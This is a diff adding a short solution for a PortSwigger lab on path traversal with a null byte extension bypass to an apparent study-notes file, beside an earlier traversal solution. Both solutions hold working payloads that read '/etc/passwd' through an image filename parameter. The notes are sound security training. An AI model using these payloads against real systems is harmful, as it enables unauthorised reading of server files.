@@ -105,3 +105,15 @@
     1. Change `/image?filename=/var/www/images/37.jpg` to `/image?filename=/var/www/images/../../../etc/passwd`
 
 </details>
+
+### Practitioner [lab](https://portswigger.net/web-security/file-path-traversal/lab-validate-file-extension-null-byte-bypass):<br>File path traversal, validation of file extension with null byte bypass
+
+</summary>
+
+***This lab contains a [path traversal](https://portswigger.net/web-security/file-path-traversal) vulnerability in the display of product images.<br><The application validates that the supplied filename ends with the expected file extension.<br>To solve the lab, retrieve the contents of the `/etc/passwd` file.***
+
+- Solution
+
+    1. Change `/image?filename=22.jpg` to `/image?filename=../../../etc/passwd%00.jpg`
+
+</details>
